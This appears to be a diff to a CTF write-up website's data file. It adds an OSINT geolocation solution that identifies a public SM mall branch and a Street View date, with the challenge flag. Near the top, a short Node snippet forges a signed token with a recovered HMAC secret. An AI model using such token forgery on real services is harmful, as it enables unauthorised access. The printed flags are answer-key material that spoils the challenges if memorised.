+const message = \`\${header}.\${payload}\`;
+
+const signature = crypto
+  .createHmac("sha256", recovery)
+  .update(message)
+  .digest("base64url");
+
+const token = \`\${message}.\${signature}\`;
+
+console.log(token);`
+      }
+    ]
+  },
+  {
+    id: 'raijinctf-2026-what-the-mall',
+    slug: 'raijinctf-2026-what-the-mall',
+    title: 'RaijinCTF 2026 - What the Mall!',
+    platform: 'Raijin CTF 2026',
+    category: 'OSINT',
+    difficulty: 'Easy',
+    date: 'Dec 2026',
+    readTime: '4 min read',
+    os: 'Image / Street View',
+    osLabel: 'CHALLENGE ARTIFACTS',
+    ip: 'OSINT / Geolocation',
+    ipLabel: 'ENVIRONMENT',
+    status: 'Solved',
+    tags: ['Raijin CTF 2026', 'OSINT', 'Geolocation', 'Google Street View'],
+    excerpt: 'An OSINT geolocation challenge requiring identification of an exact SM Supermalls branch, its city, and the Google Street View capture date from architectural details and surrounding signage.',
+    userFlag: 'RAIJIN{SMCityBicutan_Paranaque_January2022}',
+    userFlagLabel: 'FLAG',
+    rootFlag: null,
+    content: [
+      {
+        type: 'heading',
+        text: '1. Challenge Description'
+      },
+      {
+        type: 'paragraph',
+        text: 'The challenge provides an image of a familiar establishment and asks participants to identify its exact SM branch, the city where it is located, and the month and year when the image was captured.'
+      },
+      {
+        type: 'code',
+        code: `Category: OSINT
+Points: 100
+Author: ruur
+Flag Format: RAIJIN{Mall_City_MonthYear}`
+      },
+      {
+        type: 'image',
+        src: '/assets/raijinctf-what-the-mall-challenge-desc.jpg',
+        caption: 'Challenge prompt and description from RaijinCTF 2026'
+      },
+      {
+        type: 'image',
+        src: '/assets/raijinctf-what-the-mall-challenge-image.jpg',
+        caption: 'Original challenge image provided for What the Mall!'
+      },
+      {
+        type: 'heading',
+        text: '2. Initial Image Analysis'
+      },
+      {
+        type: 'paragraph',
+        text: 'Several visual clues can be observed from the provided photograph:'
+      },
+      {
+        type: 'paragraph',
+        text: '• SM Logo: A circular SM emblem mounted perpendicular to the exterior wall, establishing that the establishment belongs to the SM mall network in the Philippines.'
+      },
+      {
+        type: 'paragraph',
+        text: '• Building Architecture: A light gray or off-white exterior wall, a prominent vertical architectural column with a narrow recessed section, angled exterior sections with glass windows underneath, and a large vertical advertising billboard attached to the right side.'
+      },
+      {
+        type: 'paragraph',
+        text: '• Advertising Billboard: Positioned on the right side of the photograph with food imagery and partially visible text.'
+      },
+      {
+        type: 'paragraph',
+        text: '• Obscured Information: Blue markings are intentionally present in the original challenge image to obscure certain details, so the investigation focuses on the remaining visible landmarks and architectural features.'
+      },
+      {
+        type: 'heading',
+        text: '3. Identifying the Exact SM Branch & City'
+      },
+      {
+        type: 'paragraph',
+        text: 'Comparing the building structure—specifically the placement of the SM emblem, the vertical column, the window arrangement, and the billboard—against Google Maps and Google Street View imagery confirms the establishment is SM City Bicutan, located at Doña Soledad Avenue, corner West Service Road, Barangay Don Bosco, Parañaque City, Metro Manila, Philippines.'
+      },
+      {
+        type: 'image',
+        src: '/assets/raijinctf-what-the-mall-streetview-2026.jpg',
+        caption: 'SM City Bicutan exterior along Doña Soledad Ave in Parañaque, Metro Manila (Google Street View)'
+      },
+      {
+        type: 'paragraph',
+        text: 'For the flag, the city name is written as Paranaque (without the Spanish character ñ).'
+      },
+      {
+        type: 'heading',
+        text: '4. Determining the Image Capture Date'
+      },
+      {
+        type: 'paragraph',
+        text: 'Checking the historical Street View timeline at this exact angle reveals the matching billboard and lighting conditions from January 2022.'
+      },
+      {
+        type: 'image',
+        src: '/assets/raijinctf-what-the-mall-streetview-jan2022.jpg',
+        caption: 'Google Street View historical imagery confirming the January 2022 capture date'
+      },
+      {
+        type: 'heading',
+        text: '5. Flag Construction'
+      },
+      {
+        type: 'code',
+        code: `Mall:           SMCityBicutan
+City:           Paranaque
+Month and Year: January2022
+
+Final Flag:     RAIJIN{SMCityBicutan_Paranaque_January2022}`
+      },
+      {
+        type: 'heading',
+        text: '6. Lessons Learned'
+      },
+      {
+        type: 'paragraph',
+        text: '• Brand logos alone are rarely enough: Many SM branches share the same circular emblem, so architectural details (columns, window arrangements, and adjacent billboards) are essential.'
+      },
+      {
+        type: 'paragraph',
+        text: '• Verify the exact Street View timeline: Geolocation challenges asking for a capture date require checking historical Street View imagery rather than assuming the latest capture or mall opening date.'
+      },
+      {
+        type: 'paragraph',
+        text: '• Follow flag formatting rules carefully: Normalizing special characters (e.g., Parañaque → Paranaque) and removing spaces in MonthYear avoids rejected submissions.'
+      }
+    ]
+  },
+  {
     id: 'packetcapture-the-last-breadcrumb',
     slug: 'packetcapture-the-last-breadcrumb',
     title: 'PacketCapture CTF - The Last Breadcrumb',
@@ -4020,6 +4976,14 @@ print(bytes(x ^ y for x, y in zip(b, k)))`
 ];
 
 export const WRITEUP_CATEGORIES = [
+  {
+    id: 'raijin-ctf-2026',
+    slug: 'raijin-ctf-2026',
+    name: 'Raijin CTF 2026',
+    platform: 'Raijin CTF 2026',
+    description: 'OSINT and cybersecurity challenges from Raijin CTF 2026.',
+    year: '2026'
+  },
   {
     id: 'packetcapture-ctf-2026',
     slug: 'packetcapture-ctf-2026',
